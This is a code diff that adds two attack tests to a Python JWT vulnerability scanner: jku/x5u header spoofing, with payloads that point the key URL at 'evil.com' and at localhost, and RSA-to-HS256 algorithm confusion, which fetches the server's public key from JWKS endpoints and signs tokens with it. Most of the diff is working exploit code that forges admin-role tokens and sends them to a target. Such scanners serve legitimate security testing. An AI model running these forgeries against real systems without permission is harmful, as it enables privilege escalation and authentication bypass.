@@ -164,6 +164,21 @@ class JWTScanner:
             if exp_result:
                 results.append(exp_result)
 
+            # Test 6: jku/x5u header spoofing
+            jku_result = await self._test_jku_x5u_spoofing(
+                url, session, jwt_token, header, payload
+            )
+            if jku_result:
+                results.append(jku_result)
+
+            # Test 7: Actual RSA→HS256 confusion (forge with fetched public key)
+            if header.get("alg", "").startswith("RS"):
+                rsa_confusion = await self._test_rsa_hs256_forge(
+                    url, session, jwt_token, header, payload
+                )
+                if rsa_confusion:
+                    results.append(rsa_confusion)
+
         return results
 
     async def _extract_tokens(self, url: str, session: aiohttp.ClientSession) -> List[str]:
@@ -395,3 +410,216 @@ class JWTScanner:
                     return resp.status, len(body)
         except Exception:
             return None, 0
+
+    # ═══════════════════════════════════════════════════════════════
+    #   v5.0 ENHANCED: jku/x5u HEADER SPOOFING
+    # ═══════════════════════════════════════════════════════════════
+
+    async def _test_jku_x5u_spoofing(
+        self, url: str, session: aiohttp.ClientSession,
+        original_token: str, header: dict, payload: dict,
+    ) -> Optional[JWTResult]:
+        """Test jku (JWK Set URL) and x5u (X.509 URL) header injection.
+        
+        If the server fetches keys from the URL in jku/x5u headers without
+        validation, we can point it to our own JWKS and forge tokens.
+        """
+        parsed = urlparse(url)
+        
+        # Payloads that try to override key source URLs
+        spoofing_headers = [
+            # jku — tell server to fetch keys from a URL we control
+            {"jku": f"http://localhost:1337/.well-known/jwks.json"},
+            {"jku": f"http://127.0.0.1/.well-known/jwks.json"},
+            {"jku": f"https://{parsed.netloc}@evil.com/jwks.json"},
+            {"jku": f"https://{parsed.netloc}/.well-known/jwks.json#@evil.com"},
+            # x5u — tell server to fetch X.509 cert from URL
+            {"x5u": f"http://localhost:1337/cert.pem"},
+            {"x5u": f"http://127.0.0.1/cert.pem"},
+        ]
+
+        base_status, base_len = await self._send_with_token(url, session, original_token)
+        if not base_status:
+            return None
+
+        for spoof_hdr in spoofing_headers:
+            try:
+                # Forge a token with the spoofed header
+                forged_payload = payload.copy()
+                forged_payload["exp"] = int(time.time()) + 3600
+                if "role" in forged_payload:
+                    forged_payload["role"] = "admin"
+                if "admin" in forged_payload:
+                    forged_payload["admin"] = True
+
+                # We sign with HS256/empty key — if server trusts our spoofed jku,
+                # it would try to fetch from our URL (which we don't control here,
+                # but a status change reveals the injection)
+                forged = _forge_jwt_hs256(
+                    forged_payload, "secret",
+                    header_extra=spoof_hdr,
+                )
+
+                forge_status, forge_len = await self._send_with_token(url, session, forged)
+
+                if not forge_status:
+                    continue
+
+                # Detection heuristics:
+                # 1. Server tries to connect to our spoofed URL → may timeout/error differently
+                # 2. Server accepts the token (unlikely without real key, but worth checking)
+                spoof_key = list(spoof_hdr.keys())[0]
+                spoof_val = list(spoof_hdr.values())[0]
+
+                if forge_status < 400:
+                    return JWTResult(
+                        url=url,
+                        vulnerable=True,
+                        technique=f"JWT {spoof_key} spoofing accepted",
+                        original_token=original_token[:50] + "...",
+                        forged_token=forged[:50] + "...",
+                        confidence=0.80,
+                        details=f"{spoof_key}={spoof_val}",
+                    )
+
+                # If forged token causes a different error than normal auth failure,
+                # it may indicate the server tried to fetch the spoofed URL
+                if (base_status >= 400 and forge_status >= 500 and
+                        forge_status != base_status):
+                    return JWTResult(
+                        url=url,
+                        vulnerable=True,
+                        technique=f"JWT {spoof_key} SSRF (server fetches URL)",
+                        original_token=original_token[:50] + "...",
+                        forged_token=forged[:50] + "...",
+                        confidence=0.65,
+                        details=f"{spoof_key}={spoof_val} caused status {forge_status}",
+                    )
+
+            except Exception as e:
+                logger.debug(f"jku/x5u spoofing error: {e}")
+
+        return None
+
+    # ═══════════════════════════════════════════════════════════════
+    #   v5.0 ENHANCED: ACTUAL RSA→HS256 FORGE WITH PUBLIC KEY
+    # ═══════════════════════════════════════════════════════════════
+
+    async def _fetch_public_key_pem(
+        self, url: str, session: aiohttp.ClientSession
+    ) -> Optional[str]:
+        """Attempt to fetch the RSA public key from JWKS endpoints."""
+        parsed = urlparse(url)
+        jwks_paths = [
+            "/.well-known/jwks.json",
+            "/jwks.json",
+            "/.well-known/openid-configuration",
+            "/oauth/discovery/keys",
+            "/api/.well-known/jwks.json",
+            "/.well-known/jwt-configuration",
+        ]
+
+        for path in jwks_paths:
+            jwks_url = f"{parsed.scheme}://{parsed.netloc}{path}"
+            try:
+                async with self.semaphore:
+                    async with session.get(
+                        jwks_url, ssl=False, proxy=self.proxy,
+                        timeout=aiohttp.ClientTimeout(total=5),
+                    ) as resp:
+                        if resp.status != 200:
+                            continue
+                        body = await resp.text(errors="ignore")
+
+                # Handle OpenID discovery (returns JSON with jwks_uri)
+                if "openid-configuration" in path:
+                    try:
+                        discovery = json.loads(body)
+                        jwks_uri = discovery.get("jwks_uri")
+                        if jwks_uri:
+                            async with self.semaphore:
+                                async with session.get(
+                                    jwks_uri, ssl=False, proxy=self.proxy,
+                                    timeout=aiohttp.ClientTimeout(total=5),
+                                ) as resp2:
+                                    if resp2.status == 200:
+                                        body = await resp2.text(errors="ignore")
+                    except Exception:
+                        continue
+
+                data = json.loads(body)
+                keys = data.get("keys", [])
+                for key in keys:
+                    if key.get("kty") == "RSA":
+                        # Convert JWK to PEM format (simplified — n and e)
+                        n_b64 = key.get("n", "")
+                        e_b64 = key.get("e", "")
+                        if n_b64 and e_b64:
+                            # Return raw JWK components for HS256 signing
+                            # The "public key" for alg confusion is the raw key bytes
+                            return json.dumps(key)
+            except Exception:
+                continue
+
+        return None
+
+    async def _test_rsa_hs256_forge(
+        self, url: str, session: aiohttp.ClientSession,
+        original_token: str, header: dict, payload: dict,
+    ) -> Optional[JWTResult]:
+        """Actual RSA→HS256 algorithm confusion attack.
+        
+        Fetches the public RSA key from JWKS, then signs a new token
+        using HS256 with the public key bytes as the HMAC secret.
+        If the server naively uses the same key for verification
+        regardless of algorithm, it will accept our forged token.
+        """
+        pubkey_data = await self._fetch_public_key_pem(url, session)
+        if not pubkey_data:
+            return None
+
+        # The attack: sign with HS256 using the public key material as secret
+        # Different servers may use different representations of the key
+        key_variants = [
+            pubkey_data,                         # Raw JWK JSON string
+            pubkey_data.encode().decode("unicode_escape"),  # Unescaped
+        ]
+
+        # Try to extract just the 'n' value as bytes (some implementations use this)
+        try:
+            jwk = json.loads(pubkey_data)
+            n_val = jwk.get("n", "")
+            if n_val:
+                n_bytes = _b64url_decode(n_val)
+                key_variants.append(n_bytes.decode("latin-1"))
+        except Exception:
+            pass
+
+        forged_payload = payload.copy()
+        forged_payload["exp"] = int(time.time()) + 3600
+        if "role" in forged_payload:
+            forged_payload["role"] = "admin"
+
+        base_status, base_len = await self._send_with_token(url, session, original_token)
+
+        for key_material in key_variants:
+            try:
+                forged = _forge_jwt_hs256(forged_payload, key_material)
+                forge_status, forge_len = await self._send_with_token(
+                    url, session, forged
+                )
+
+                if forge_status and forge_status < 400:
+                    return JWTResult(
+                        url=url,
+                        vulnerable=True,
+                        technique="JWT RSA→HS256 algorithm confusion",
+                        original_token=original_token[:50] + "...",
+                        forged_token=forged[:50] + "...",
+                        confidence=0.95,
+                        details="Forged HS256 token with RSA public key accepted!",
+                    )
+            except Exception as e:
+                logger.debug(f"RSA→HS256 forge attempt failed: {e}")
+
+        return None
